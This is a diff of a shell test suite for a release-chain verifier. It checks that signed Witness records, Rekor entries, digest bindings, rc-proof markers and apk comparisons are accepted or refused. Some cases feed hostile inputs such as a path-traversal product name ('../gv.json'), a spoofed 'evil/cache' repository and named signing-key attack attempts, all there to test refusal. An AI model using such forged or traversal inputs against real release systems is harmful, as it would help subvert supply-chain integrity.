-expect_ok     "PR4 check-list: scanners, acceptance and runtime of both runners, each verified, each for Build's digests, is accepted" $(CLS cl_ok)
-expect_refuse "PR4 check-list: a missing record (the arm runner's runtime) is refused, naming Check, the runner and the record" "check|ubuntu-24.04-arm|runtime|missing" $(CLS cl_missing)
-expect_refuse "PR4 check-list: one runner's three records alone (the other runner's directory missing) are refused" "check|ubuntu-24.04-arm|missing" $(CLS cl_missing_runner)
-expect_refuse "PR4 check-list: a directory that is not one of the two runners (ubuntu-24.04-arm64) is refused" "check|extra|ubuntu-24.04-arm64" $(CLS cl_extra_runner)
-expect_refuse "PR4 check-list: a seventh record, an arm64 record, is refused" "check|extra|witness-arm64" $(CLS cl_arm64_record)
-expect_refuse "PR4 check-list: one runner's record presented as the other runner's is refused as a duplicate" "check|scanners|duplicate" $(CLS cl_crossrunner)
-expect_refuse "PR4 check-list: a record with no Rekor entries file beside it is refused, naming Rekor" "rekor" $(CLS cl_norekor)
-expect_refuse "PR4 check-list: a stray file beside a record is refused as extra" "check|extra|notes.txt" $(CLS cl_stray)
-expect_refuse "PR4 check-list: a renamed copy of the entries file is refused as extra" "check|extra|rekor.json.bak" $(CLS cl_bak)
-expect_refuse "PR4 check-list: a second entries file under another name is refused as extra" "check|extra|other.rekor.json" $(CLS cl_two)
-expect_refuse "PR4 check-list: an entries file with its record missing is refused as missing" "check|runtime|missing" $(CLS cl_alone)
-expect_refuse "PR4 check-list: an entries file that is a symlink is refused" "check|symlink|acceptance" $(CLS cl_sym)
-expect_refuse "PR4 check-list: an extra record is refused, naming it" "check|extra" $(CLS cl_extra)
-expect_refuse "PR4 check-list: a stray file inside a record directory is refused" "check|stray.json" $(CLS cl_stray2)
-expect_refuse "PR4 check-list: two records swapped between their slots (a substitution) are refused" "check|scanners" $(CLS cl_swapped)
-expect_refuse "PR4 check-list: the scanners record presented twice (as acceptance) is refused" "check|acceptance" $(CLS cl_dup)
-expect_refuse "PR4 check-list: a record substituted under another step's name is refused" "check|runtime" $(CLS cl_subst)
-expect_refuse "PR4 check-list: an unverifiable (unsigned) record is refused, naming the record" "check|runtime|signature" $(CLS cl_unverifiable)
-expect_refuse "PR4 check-list: a slot holding a record of the job check-arm64 (wrong job) is refused" "check|check-arm64" $(CLS cl_wrongjob)
-expect_refuse "PR4 check-list: a record with no material digest list is refused" "check|scanners|digests" $(CLS cl_nomat)
-expect_refuse "PR4 check-list: a product named like the digest list does not stand in for the material" "check|scanners|digests" $(CLS cl_prodonly)
-expect_refuse "PR4 check-list: two material subjects for the digest list are refused" "check|scanners|digests" $(CLS cl_dupmat)
-expect_refuse "PR4 check-list: six valid records whose digests match EACH OTHER but not Build's verified digests are refused" "check|digest" $(CLS cl_alt_digests)
-expect_refuse "PR4 check-list: one record for other digests among five right ones is refused" "check|runtime|digest" $(CLS cl_onebad_digests)
-expect_refuse "PR4 check-list: against another digest list of Build's none of the records matches" "check|digest" $(CLS cl_ok digests-other)
-expect_refuse "PR4 check-list: an empty directory is refused" "check|missing" $(CLS cl_empty)
-# ruling G: bind-check, the same binding for the one file of Check's scanners record that Release uses (govulncheck.json)
-BC() { echo bind-check --policy "$work/policy.json" --record "$work/$1.json" --digests "$work/${3:-digests}.json" --file "$work/${2:-gv}.json" --product "${4:-check-results/govulncheck.json}"; }
-expect_ok     "G bind-check: govulncheck.json equal to the product of Check's verified scanners record, for Build's digests, is accepted" $(BC gv_ok)
-expect_refuse "G bind-check: a file that is not the one Check's record holds is refused" "check|govulncheck.json|digest" $(BC gv_ok gv-other)
-expect_refuse "G bind-check: a record that holds another file's hash is refused" "check|govulncheck.json|digest" $(BC gv_otherfile)
-expect_refuse "G bind-check: a record with no govulncheck.json product is refused" "check|govulncheck.json" $(BC gv_noprod)
-expect_refuse "G bind-check: two products of that name are refused" "check|govulncheck.json" $(BC gv_dup)
-expect_refuse "G bind-check: a material subject of that name does not count as the product" "check|govulncheck.json" $(BC gv_material)
-expect_refuse "G bind-check: the record of another step (acceptance) is refused: a record is accepted only for the scanners step" "check|scanners" $(BC gv_wrongstep)
-expect_refuse "G bind-check: a record about another digest list than Build's is refused" "check|digests" $(BC gv_otherdigests)
-expect_refuse "G bind-check: against another digest list of Build's the record does not match" "check|digests" $(BC gv_ok gv digests-other)
-expect_refuse "G bind-check: a record with no material digest list is refused" "check|digests" $(BC gv_nomat)
-expect_refuse "G bind-check: an unsigned record is refused" "check|signature" $(BC gv_unsigned)
-expect_refuse "G bind-check: a product name outside check-results/ is refused" "check|product" $(BC gv_ok gv digests ../gv.json)
-expect_refuse "G bind-check: a product name that is not a plain file of check-results/ is refused" "check|product" $(BC gv_ok gv digests check-results/a/b.json)
+# ruling G: bind-check, the same binding for the one file of the scanners record that Release uses (govulncheck.json);
+# the record is a record of stage build
+BC() { echo bind-check --policy "$work/policy.json" --record "$work/$1.json" --file "$work/${2:-gv}.json" --product \
+  "${3:-check-results/govulncheck.json}"
+}
+expect_ok "G bind-check: govulncheck.json equal to the product of the verified scanners record is accepted" \
+  $(BC gv_ok)
+expect_refuse "G bind-check: a file that is not the one the record holds is refused" "build|govulncheck.json|digest" \
+  $(BC gv_ok gv-other)
+expect_refuse "G bind-check: a record that holds another file's hash is refused" "build|govulncheck.json|digest" \
+  $(BC gv_otherfile)
+expect_refuse "G bind-check: a record with no govulncheck.json product is refused" "build|govulncheck.json" \
+  $(BC gv_noprod)
+expect_refuse "G bind-check: two products of that name are refused" "build|govulncheck.json" $(BC gv_dup)
+expect_refuse "G bind-check: a material subject of that name does not count as the product" "build|govulncheck.json" \
+  $(BC gv_material)
+expect_refuse \
+  "G bind-check: the record of another step (acceptance) is refused: a record is accepted only for the scanners step" \
+  "build|scanners" $(BC gv_wrongstep)
+expect_refuse "G bind-check: an unsigned record is refused" "build|signature" $(BC gv_unsigned)
+expect_refuse "G bind-check: a product name outside check-results/ is refused" "build|product" $(BC gv_ok gv ../gv.json)
+expect_refuse "G bind-check: a product name that is not a plain file of check-results/ is refused" "build|product" \
+  $(BC gv_ok gv check-results/a/b.json)
+expect_ok "G bind-check: a record with no material digest list is accepted: Build's digests.json is no input of it" \
+  $(BC gv_nomat)
+expect_ok \
+  "G bind-check: a record whose material names another digest list than Build's is accepted for the same reason" \
+  $(BC gv_otherdigests)
+rc=0
+run bind-check --policy "$work/policy.json" --record "$work/gv_ok.json" --digests "$work/digests.json" --file \
+  "$work/gv.json" --product check-results/govulncheck.json \
+  || rc=$?
+if [ "$rc" = 2 ]
+then ok "G bind-check: --digests is no flag any more (usage error)"
+else bad "G bind-check with --digests must exit 2, got $rc"
+fi
 expect_refuse "PR4 bind-items: a record signed by a key the manifest does not name is refused" "build|signature" $(BI bi_otherkey)
-expect_ok     "B-F2 bind-check REAL: the committed Witness 0.12.0 scanners record (digest in the material body, no material subject) binds govulncheck.json for Build's digests" $(BC gv_real gv-real digests-real)
-expect_refuse "B-F2 bind-check REAL: the real record against another digest list than its material body holds is refused" "check|digests" $(BC gv_real gv-real digests)
-expect_refuse "B-F2 bind-check REAL: a file that is not the real record's product is refused" "check|govulncheck.json|digest" $(BC gv_real gv digests-real)
-expect_refuse "B-F2 bind-check REAL: the real record holding another product hash is refused" "check|govulncheck.json|digest" $(BC gv_real_other gv-real digests-real)
-expect_ok     "B-F2 check-list REAL: the real scanners record among five more records for its digest list is accepted" $(CLS cl_real digests-real)
-expect_refuse "B-F2 check-list REAL: the real scanners record against another digest list is refused" "check|scanners|digest" $(CLS cl_real digests)
-expect_ok     "B-F2 bind-check: the material body names other files too (the real one names the whole tree): only witness-build/digests.json counts" $(BC gv_manyfiles)
-expect_ok     "B-F2 check-list: other files in the material body do not matter" $(CLS cl_manyfiles)
-expect_refuse "B-F2 bind-check: a material SUBJECT with Build's digest and no body entry is refused" "check|digests" $(BC gv_forged)
-expect_refuse "B-F2 check-list: a material SUBJECT with Build's digest and no body entry is refused" "check|scanners|digests" $(CLS cl_forged)
-expect_refuse "B-F2 bind-check: two material attestations are refused (exactly one)" "check|digests" $(BC gv_dupmat)
-expect_refuse "B-F2 bind-check: two material attestations, one for another list, are refused" "check|digests" $(BC gv_dupmat_other)
-for _mk in list str entry_str entry_empty sha_num sha_list sha_null otherpath; do
-  expect_refuse "B-F2 bind-check: a material body '$_mk' is refused, never a traceback" "check|digests" $(BC gv_mal_$_mk)
-  expect_refuse "B-F2 check-list: a material body '$_mk' is refused, never a traceback" "check|scanners|digests" $(CLS cl_mal_$_mk)
-done
-expect_refuse "PR4 check-list: a record signed by a key the manifest does not name is refused" "check|signature" $(CLS cl_otherkey)
-expect_refuse "PR4 check-list: a record signed by the throwaway key is refused" "check|signature|manifest key" $(CLS cl_throwaway)
-expect_refuse "G bind-check: a record signed by a key the manifest does not name is refused" "check|signature" $(BC gv_otherkey)
+expect_ok "B-F2 bind-check REAL: the committed Witness 0.12.0 scanners record binds govulncheck.json" \
+  $(BC gv_real gv-real)
+expect_refuse "B-F2 bind-check REAL: a file that is not the real record's product is refused" \
+  "build|govulncheck.json|digest" $(BC gv_real gv)
+expect_refuse "B-F2 bind-check REAL: the real record holding another product hash is refused" \
+  "build|govulncheck.json|digest" $(BC gv_real_other gv-real)
+expect_refuse "G bind-check: a record signed by a key the manifest does not name is refused" "build|signature" \
+  $(BC gv_otherkey)
 
 # ---- cutover prep (advisor Oct 12; REQ-CHAIN-001-AC6): the rc-proof marker, bin/chain-bytes-sha.py and `chain-verify.py rc-proof` ----
 # bin/chain-bytes-sha.py defines the chain-file set ONCE: the workflow release.yml (the one release file; no stage-*.yml exists), every script a row of .github/policy/chain-scripts.json lists, and every file
@@ -2049,10 +2206,9 @@ expect_refuse "G bind-check: a record signed by a key the manifest does not name
 cat > "$work/mkmarker.py" <<'PY'
 import hashlib, json, sys
 out, rc_tag, run_id, chain, d = sys.argv[1:6]
-M = {"build": "witness-build/build-collection.json", "sign": "provenance/provenance.json", "rekor": "provenance/provenance.rekor.json",
-     "rebuild": "witness-rebuild/rebuild-collection.json", "hostile_verdict": "hostile-results/hostile-results.json"}
-for r in ("ubuntu-24.04", "ubuntu-24.04-arm"):
-    for s in ("scanners", "acceptance", "runtime"): M["%s-%s" % (s, r)] = "witness-check/%s/witness-%s/%s-collection.json" % (r, s, s)
+M = {"build": "witness-build/build-collection.json", "sign": "provenance/provenance.json", "rekor": "provenance/provenance.rekor.json"}
+for r in ("ubuntu-24.04",):
+    for s in ("scanners",): M["%s-%s" % (s, r)] = "witness-check/%s/witness-%s/%s-collection.json" % (r, s, s)
 rec = {k: hashlib.sha256(open("%s/%s" % (d, v), "rb").read()).hexdigest() for k, v in M.items()}
 json.dump({"rc_tag": rc_tag, "run_id": run_id, "chain_sha256": chain, "records": rec}, open(out, "w"), indent=1, sort_keys=True)
 PY
@@ -2184,7 +2340,10 @@ r = dict(m["records"]); del r["rekor"]; save("norekor", dict(m, records=r))     
 r = dict(m["records"]); r["extra"] = "0" * 64; save("extrarecord", dict(m, records=r))
 r = dict(m["records"]); r["build"] = "XYZ"; save("badrecord", dict(m, records=r))
 r = dict(m["records"]); r["arm64"] = "0" * 64; save("arm64record", dict(m, records=r))      # no arm64 record exists
-r = dict(m["records"]); del r["runtime-ubuntu-24.04-arm"]; save("nochiprecord", dict(m, records=r))
+r = dict(m["records"]); del r["scanners-ubuntu-24.04"]; save("nochiprecord", dict(m, records=r))
+r = dict(m["records"]); r["rebuild"] = "0" * 64; save("rebuildrecord", dict(m, records=r))      # REQ-REL-017-AC12: a Rebuild record is no record of the run
+r = dict(m["records"]); r["scanners-ubuntu-24.04-arm"] = "0" * 64; save("armrecord", dict(m, records=r))      # the second chip makes no Check record
+r = dict(m["records"]); r["runtime-ubuntu-24.04"] = "0" * 64; save("runtimerecord", dict(m, records=r))      # the release runs no runtime check
 r = dict(m["records"]); r["scanners"] = r.pop("scanners-ubuntu-24.04"); save("oldscanners", dict(m, records=r))      # a Check record keyed by its step alone, no runner
 save("other", dict(m, chain_sha256="0" * 64))
 open("%s/marker-dup.json" % w, "w").write(open(sys.argv[1]).read().replace('"rc_tag"', '"run_id": "1", "rc_tag"', 1))
@@ -2201,7 +2360,10 @@ cm_no "AC6 marker: a record digest missing is refused" "shape" "$C2" "$work/mark
 cm_no "AC6 marker: a marker without its rekor record row is refused (ratify B: every signature keeps its Rekor entry)" "shape" "$C2" "$work/marker-norekor.json"
 cm_no "AC6 marker: an extra record digest is refused" "shape" "$C2" "$work/marker-extrarecord.json"
 cm_no "AC6 marker: an arm64 record digest is refused (Check has no arm64 record)" "shape" "$C2" "$work/marker-arm64record.json"
-cm_no "AC6 marker: a marker without one chip's Check record (runtime-ubuntu-24.04-arm) is refused" "shape" "$C2" "$work/marker-nochiprecord.json"
+cm_no "AC6 marker: a marker without the Check record (scanners-ubuntu-24.04) is refused" "shape" "$C2" "$work/marker-nochiprecord.json"
+cm_no "REL-017-AC12 marker: a Rebuild record digest is refused (the release has no rebuild stage)" "shape" "$C2" "$work/marker-rebuildrecord.json"
+cm_no "REL-017-AC12 marker: a second chip's Check record digest (scanners-ubuntu-24.04-arm) is refused" "shape" "$C2" "$work/marker-armrecord.json"
+cm_no "REL-017-AC12 marker: a runtime Check record digest is refused (the release runs no runtime check)" "shape" "$C2" "$work/marker-runtimerecord.json"
 cm_no "AC6 marker: a Check record keyed by its step alone (scanners) is refused" "shape" "$C2" "$work/marker-oldscanners.json"
 cm_no "AC6 marker: a record digest that is not a sha256 is refused" "records" "$C2" "$work/marker-badrecord.json"
 cm_no "AC6 marker: a sha for other bytes (all zero) is refused, naming the bytes" "bytes" "$C2" "$work/marker-other.json"
@@ -2223,60 +2385,6 @@ import json, sys
 m = json.load(open(sys.argv[1])); json.dump(dict(m, rc_tag="v0.3.0-rc3", chain_sha256=sys.argv[3]), open("%s/marker-rc3.json" % sys.argv[2], "w"))
 PY
 cm_no "AC6 marker: the sha equals the commit's but the rc tag's commit holds other chain files: refused" "rc tag" "$C_AFTER" "$work/marker-rc3.json"
-# ---- chain-verify.py rc-proof: the rc run's records, verified under the rc tag's identities, and the marker's digests
-RCP() { echo rc-proof --marker "${3:-$MK}" --commit "${2:-$C2}" --repo "$RG" --records "$work/$1" --template "$work/template.json" \
-          --repository "${RCREPO:-fosterstack/cache}"; }
-expect_ok "AC6 rc-proof: the marker, the commit and a complete rc run (Build, Sign with its Rekor stub, Rebuild, the four Check records, the hostile verdict) are accepted" $(RCP rc_ok)
-expect_refuse "REKOR rc-proof: a complete rc run whose Rebuild record has no entries file is refused, naming Rekor" "rekor" $(RCP rc_norekor_rebuild)
-expect_refuse "REKOR rc-proof: a complete rc run whose Check runtime record has no entries file is refused, naming Rekor" "rekor" $(RCP rc_norekor_check)
-expect_ok "AC6 rc-proof: the same proof is accepted at a later commit with the same chain files" $(RCP rc_ok "$C3")
-expect_refuse "AC6 rc-proof: a marker for other bytes is refused before any record is read" "marker|bytes" $(RCP rc_ok "$cother")
-expect_refuse "AC6 rc-proof: a missing marker file is refused" "marker|missing" $(RCP rc_ok "$C2" "$work/no-such-marker.json")
-expect_refuse "AC6 rc-proof: an rc tag that is not an ancestor of the commit is refused" "marker|ancestor" $(RCP rc_ok "$C2" "$work/marker-rc2.json")
-expect_refuse "AC6 rc-proof: a final tag in the marker is refused" "marker|rc_tag" $(RCP rc_ok "$C2" "$work/marker-final.json")
-expect_refuse "AC6 rc-proof: Sign's provenance whose built commit is not the rc tag's commit (a moved or recreated tag) is refused naming the commit" "marker|built|commit" $(RCP rc_othersrc)
-expect_refuse "AC6 rc-proof: Sign's provenance that names no built commit is refused" "marker|built|commit" $(RCP rc_nosrc)
-expect_refuse "AC6 rc-proof: Sign's provenance made for another tag is refused (the rc tag's identity)" "sign|v0.3.1" $(RCP rc_badsign)
-expect_refuse "AC6 rc-proof: a missing Check record (the arm runner's runtime) is refused" "check|ubuntu-24.04-arm|runtime|missing" $(RCP rc_check_missing)
-expect_refuse "AC6 rc-proof: Rebuild's record about other digests is refused" "rebuild|digest" $(RCP rc_rebuild_other)
-expect_refuse "AC6 rc-proof: a hostile verdict in which an attempt was accepted is refused" "mint_sign_cert" $(RCP rc_hostile_accepted)
-expect_refuse "AC6 rc-proof: a hostile verdict with a missing case row stays an error, not a skip" "read_sign_key" $(RCP rc_hostile_missing)
-expect_refuse "AC6 rc-proof: a hostile verdict whose bytes are not the ones the marker names is refused (digest)" "marker|digest|hostile_verdict" $(RCP rc_hostile_reworded)
-expect_refuse "AC6 rc-proof: hostile rows whose exit code is 2 (not the verifier's refusal status 1) are refused" "hostile|exit" $(RCP rc_hostile_exit2)
-expect_refuse "AC6 rc-proof: a null attempt row is a refusal naming the hostile verdict, not a traceback" "hostile|row" $(RCP rc_hostile_null)
-expect_refuse "AC6 rc-proof: an exit code of true is not an integer exit status and is refused" "hostile|exit" $(RCP rc_hostile_boolexit)
-expect_refuse "AC6 rc-proof: an exit code of 1.0 on a refused row is not an integer exit status and is refused" "hostile|exit" $(RCP rc_hostile_floatexit)
-expect_refuse "AC6 rc-proof: the positive control's exit code 0.0 is not an integer exit status and is refused" "hostile|control" $(RCP rc_hostile_floatctl)
-# a marker that names this verdict's bytes
-python3 "$work/mkmarker.py" "$work/marker-digestcause.json" v0.3.0-rc1 1 "$S1" "$work/rc_hostile_digestcause"
-expect_refuse "AC6 rc-proof: hand_sign_code refused at the attestation check (a digest mismatch), not its format check" \
-  "cause" $(RCP rc_hostile_digestcause "$C2" "$work/marker-digestcause.json")
-python3 - "$work/marker-ok.json" "$work" <<'PY'
-import json, sys
-m = json.load(open(sys.argv[1])); r = dict(m["records"]); r["sign"] = "f" * 64
-json.dump(dict(m, records=r), open("%s/marker-signdigest.json" % sys.argv[2], "w"))
-PY
-expect_refuse "AC6 rc-proof: a record whose sha256 is not the marker's is refused naming the record" "marker|digest|sign" $(RCP rc_ok "$C2" "$work/marker-signdigest.json")
-python3 - "$work/marker-ok.json" "$work" <<'PY'
-import json, sys
-m = json.load(open(sys.argv[1])); r = dict(m["records"]); r["runtime-ubuntu-24.04-arm"] = "f" * 64
-json.dump(dict(m, records=r), open("%s/marker-armdigest.json" % sys.argv[2], "w"))
-PY
-expect_refuse "AC6 rc-proof: the arm runner's runtime record whose sha256 is not the marker's is refused naming the record" "marker|digest|runtime-ubuntu-24.04-arm" $(RCP rc_ok "$C2" "$work/marker-armdigest.json")
-# the marker's run id is bound to the records: Sign's provenance (verified under the rc tag's identity) names
-# the run it ran in
-python3 - "$work/marker-ok.json" "$work" <<'PY'
-import json, sys
-m = json.load(open(sys.argv[1])); json.dump(dict(m, run_id="2"), open("%s/marker-run2.json" % sys.argv[2], "w"))
-json.dump(dict(m, run_id="11"), open("%s/marker-run11.json" % sys.argv[2], "w"))
-PY
-expect_refuse "AC6 rc-proof: a marker whose run id is not the run Sign's provenance names (2, the provenance names 1) is refused naming the run" "marker|run" $(RCP rc_ok "$C2" "$work/marker-run2.json")
-expect_refuse "AC6 rc-proof: a run id that merely starts with the provenance's (11 against 1) is refused" "marker|run" $(RCP rc_ok "$C2" "$work/marker-run11.json")
-RCREPO=evil/cache; rcargs=$(RCP rc_ok); RCREPO=
-expect_refuse "AC6 rc-proof: a run of another repository (the provenance names fosterstack/cache) is refused" "marker|run|repository" $rcargs
-rc=0; python3 "$cv" rc-proof --help > /dev/null 2>&1 || rc=$?
-[ "$rc" = 0 ] && ok "AC6 rc-proof: the subcommand exists (usage)" || bad "AC6 rc-proof: no such subcommand (exit $rc)"
-expect_refuse "AC6 rc-proof: a Check record signed by a key the manifest does not name is refused" "check|signature" $(RCP rc_check_otherkey)
 # every KMS Sign call the fake aws ever received is the pinned form, and there were exactly as many as successful signs plus the S1 cases (where
 # the log or the bundle was bad and Sign refused it); never one for a refusal of the check itself
 n=$(grep -c . "$work/kmssign-all.log" 2> /dev/null || true)
@@ -2290,147 +2398,35 @@ leakfiles=$( { grep -r -l -F -e "$SENT_TOK" -e "$SENT_URL" -e "$SENT_CIT" "$work
                find "${TMPDIR:-/tmp}" -maxdepth 3 -type f -newer "$MARK" -not -path "$work/*" -print0 2> /dev/null | xargs -0 grep -l -F -e "$SENT_TOK" -e "$SENT_URL" -e "$SENT_CIT" 2> /dev/null || true; } | sort -u)
 if [ -z "$leakfiles" ]; then ok "001-AC3 the token sentinels appear in no file written under the work dir, the current directory or the temp dir"; else bad "001-AC3 a token sentinel was written to: $(echo "$leakfiles" | head -3 | tr '\n' ' ')"; fi
 
-# ---- apk-compare (the owner's rule of Oct 21 2026: the comparison of Build's and Rebuild's apks runs in a job without a key; Release reads only its small result file) ----
-# bin/release-compare.sh writes apk-compare/apk-compare.json (verdict pass, four pairs with the apk-tool digest of both apks); `apk-compare` checks that file
-# against Build's attested apk digests (witness-build/digests.json keys apk-<variant>-<amd64|arm64>) and accepts only pass, exactly four pairs, rebuild == build == attested
-python3 - "$work" <<'PY'
-import hashlib, json, sys
-w = sys.argv[1]
-def h(x): return "sha256:" + hashlib.sha256(x.encode()).hexdigest()
-dig = {"image-production": h("ip"), "image-fips": h("if")}
-pairs = []
-for arch in ("amd64", "arm64"):
-    for variant, name in (("standard", "fscache-0.3.0-r0.apk"), ("fips", "fscache-fips-0.3.0-r0.apk")):
-        d = h("data-%s-%s" % (variant, arch)); dig["apk-%s-%s" % (variant, arch)] = d
-        pairs.append({"arch": arch, "variant": variant, "name": name, "build_digest": d, "rebuild_digest": d})
-json.dump(dig, open(w + "/acd.json", "w"))
-good = {"verdict": "pass", "pairs": pairs}
-def put(name, obj): json.dump(obj, open(w + "/ac_" + name + ".json", "w"))
-def mod(f):
-    o = json.loads(json.dumps(good)); f(o); return o
-put("good", good)
-put("fail", mod(lambda o: o.update(verdict="fail")))
-put("noverdict", mod(lambda o: o.pop("verdict")))
-put("Pass", mod(lambda o: o.update(verdict="Pass")))
-put("three", mod(lambda o: o["pairs"].pop()))
-put("five", mod(lambda o: o["pairs"].append(dict(o["pairs"][0], variant="fips", name="fscache-fips-0.3.0-r0.apk", arch="amd64"))))
-put("dup", mod(lambda o: o["pairs"].__setitem__(3, dict(o["pairs"][2]))))
-put("wrongdigest", mod(lambda o: o["pairs"][1].update(build_digest=h("other"), rebuild_digest=h("other"))))
-put("rebuilddiffers", mod(lambda o: o["pairs"][2].update(rebuild_digest=h("other"))))
-put("extrakey", mod(lambda o: o["pairs"][0].update(note="x")))
-put("extratop", mod(lambda o: o.update(note="x")))
-put("oldsha", mod(lambda o: o["pairs"][0].update(build_sha256="a" * 64)))
-put("badname", mod(lambda o: o["pairs"][0].update(name="fscache-evil.apk")))
-put("badnamefips", mod(lambda o: o["pairs"][1].update(name="fscache-0.3.0-r0.apk")))
-put("badarch", mod(lambda o: o["pairs"][0].update(arch="x86_64")))
-put("badvariant", mod(lambda o: o["pairs"][0].update(variant="debug")))
-put("pairsnotlist", mod(lambda o: o.update(pairs={"a": 1})))
-open(w + "/ac_notjson.json", "w").write("{not json")
-open(w + "/ac_array.json", "w").write("[]")
-d2 = json.loads(json.dumps(dig)); d2.pop("apk-fips-arm64"); json.dump(d2, open(w + "/acd_missing.json", "w"))
-PY
-RAPK() { echo --rapk "$work/rapk_amd64.json" --rapk "$work/${1:-rapk_arm64}.json"; }
-BAPK() { echo --build-apk "$work/bapk_amd64.json" --build-apk "$work/${1:-bapk_arm64}.json"; }   # ROW 2: Build's two signed apk records, one per runner
-ACB() { echo apk-compare --policy "$work/policy.json" --record "$work/rebuild_acr.json"; }
-ACN() { echo $(ACB) --file "$work/ac_good.json" --digests "$work/acd.json" $(BAPK); }
-ACV() { echo $(ACB) --file "$work/ac_$1.json" --digests "$work/${2:-acd}.json" $(RAPK) $(BAPK); }
-expect_ok     "apk-compare: the good result (pass, four pairs, rebuild == build == Build's attested digest) is accepted" $(ACV good)
-for c in fail noverdict Pass; do expect_refuse "apk-compare: the verdict '$c' is refused (only the exact word pass)" "apk-compare|verdict" $(ACV $c); done
-expect_refuse "apk-compare: three pairs are refused" "apk-compare|four" $(ACV three)
-expect_refuse "apk-compare: five pairs are refused" "apk-compare|four" $(ACV five)
-expect_refuse "apk-compare: a pair twice (and another missing) is refused" "apk-compare|pair" $(ACV dup)
-expect_refuse "apk-compare: a Build digest that is not the one Build attested is refused" "apk-compare|attested" $(ACV wrongdigest)
-expect_refuse "apk-compare: a Rebuild digest that differs from Build's is refused" "apk-compare|rebuild" $(ACV rebuilddiffers)
-expect_refuse "apk-compare: an extra key in a pair is refused" "apk-compare|key" $(ACV extrakey)
-expect_refuse "apk-compare: an extra top-level key is refused" "apk-compare|key" $(ACV extratop)
-expect_refuse "apk-compare: the former build_sha256 key in a pair is refused as an unknown key" "keys" $(ACV oldsha)
-expect_refuse "apk-compare: a standard apk named like nothing Build makes is refused" "apk-compare|name" $(ACV badname)
-expect_refuse "apk-compare: a fips apk with the standard name is refused" "apk-compare|name" $(ACV badnamefips)
-expect_refuse "apk-compare: an architecture other than amd64 and arm64 is refused" "apk-compare|arch" $(ACV badarch)
-expect_refuse "apk-compare: a variant other than standard and fips is refused" "apk-compare|variant" $(ACV badvariant)
-expect_refuse "apk-compare: pairs that are not a list are refused" "apk-compare|pairs" $(ACV pairsnotlist)
-expect_refuse "apk-compare: a file that is not JSON is refused" "apk-compare|json" $(ACV notjson)
-expect_refuse "apk-compare: a JSON array in place of the object is refused" "apk-compare|object" $(ACV array)
-expect_refuse "apk-compare: a missing result file is refused" "apk-compare|missing" apk-compare --policy "$work/policy.json" --record "$work/rebuild_acr.json" --file "$work/ac_nothere.json" --digests "$work/acd.json" $(RAPK) $(BAPK)
-expect_refuse "apk-compare: Build's attested list without an apk digest is refused" "apk-compare|attested" $(ACV good acd_missing)
-# the verdict and the rebuild digests come from Rebuild's verified record, never from the unsigned result file alone
-expect_refuse "apk-compare: a result that says pass for digests Rebuild's verified record does not attest is refused" "rebuild" apk-compare --policy "$work/policy.json" --record "$work/rebuild_acr_forged.json" --file "$work/ac_good.json" --digests "$work/acd.json" $(RAPK) $(BAPK)
-expect_refuse "apk-compare: a good result beside a Rebuild record signed by the throwaway key is refused" "rebuild|signature" apk-compare --policy "$work/policy.json" --record "$work/rebuild_acr_throwaway.json" --file "$work/ac_good.json" --digests "$work/acd.json" $(RAPK) $(BAPK)
-# ROW 1: apks are compared with the SIGNED rapk records (--rapk, one per witness), never Rebuild's unsigned digests.json
-R1="apk-compare: Rebuild's unsigned digests.json and no signed rapk record is refused"
-expect_refuse "$R1" "rapk|signed" $(ACN)
-R1="apk-compare: one signed rapk record instead of two is refused"
-expect_refuse "$R1" "rapk" $(ACN) --rapk "$work/rapk_amd64.json"
-R1="apk-compare: a rapk record attesting another apk digest than the pair's is refused"
-expect_refuse "$R1" "rapk|digest" $(ACN) $(RAPK rapk_arm64_other)
-R1="apk-compare: a rapk record signed by the throwaway key is refused"
-expect_refuse "$R1" "rapk|signature" $(ACN) $(RAPK rapk_arm64_throwaway)
-# REAL apk bytes: the apk-tool digest (control+data) is in Build's digests.json and the result file; Witness's whole-file sha256 is in the signed rapk records; they differ for every real apk
-RAC() { echo apk-compare --policy "$work/policy.json" --record "$work/$1.json" --file "$work/$2.json" --digests "$work/$3.json" --rapk "$work/$4.json" --rapk "$work/$5.json" --build-apk "$work/${6:-bapk_real_amd64}.json" --build-apk "$work/${7:-bapk_real_arm64}.json"; }
-for k in standard-amd64 standard-arm64 fips-amd64 fips-arm64; do
-  [ "$(python3 -I "$root/bin/apk-tool.py" digest "$work/real-$k.apk")" = "$(python3 -c 'import json,sys; print(json.load(open(sys.argv[1]))["apk-"+sys.argv[2]])' "$work/acr-real.json" "$k")" ] \
-    && ok "apk-compare: the real apk $k holds the control+data digest apk-tool prints in Build's list" || bad "apk-compare: fixture, the real apk $k digest is not apk-tool's"
-done
-expect_ok     "apk-compare REAL: a real apk (whole-file sha256 differs from control+data digest) with a whole-file rapk attestation and a control+data Build attestation is accepted" $(RAC rebuild_real ac_real_good acr-real rapk_real_amd64 rapk_real_arm64)
-expect_refuse "apk-compare REAL: a wrong whole-file sha256 in a signed rapk record is refused" "apk|rapk|digest" $(RAC rebuild_real ac_real_good acr-real rapk_real_amd64 rapk_real_arm64_wrong)
-expect_refuse "apk-compare REAL: a wrong control+data digest in the result file is refused" "apk|attested|digest" $(RAC rebuild_real ac_real_wrongcd acr-real rapk_real_amd64 rapk_real_arm64)
-expect_refuse "apk-compare REAL: a control+data digest in a rapk record never satisfies the whole-file check" "apk|rapk|digest|whole" $(RAC rebuild_real ac_real_good acr-real rapk_real_amd64_cd rapk_real_arm64_cd)
-expect_refuse "apk-compare REAL: a whole-file sha256 in Build's list and the result file never satisfies the control+data check" "apk|attested|digest|control" $(RAC rebuild_realwhole ac_real_whole acr-realwhole rapk_real_amd64 rapk_real_arm64)
-expect_refuse "apk-compare REAL: a control+data result file beside a Build list that holds whole-file digests is refused" "apk|attested|digest" $(RAC rebuild_realwhole ac_real_good acr-realwhole rapk_real_amd64 rapk_real_arm64)
-# B-F3: the records Build's apk step and Rebuild's rapk step really write share subjects (git, admission.json): only the apk products out/<arch>/<name>.apk are collected
-expect_ok     "B-F3 apk-compare: two records per step in the real shape, sharing their git subjects and file:admission.json, are accepted" $(ACB) --file "$work/ac_good.json" --digests "$work/acd.json" --rapk "$work/rapk_shaped_amd64.json" --rapk "$work/rapk_shaped_arm64.json" --build-apk "$work/bapk_shaped_amd64.json" --build-apk "$work/bapk_shaped_arm64.json"
-expect_refuse "B-F3 apk-compare: real-shape records with a wrong whole-file digest in a rapk record are refused" "rapk|build|digest|whole" $(ACB) --file "$work/ac_good.json" --digests "$work/acd.json" --rapk "$work/rapk_shaped_amd64.json" --rapk "$work/rapk_shaped_arm64_wrong.json" --build-apk "$work/bapk_shaped_amd64.json" --build-apk "$work/bapk_shaped_arm64.json"
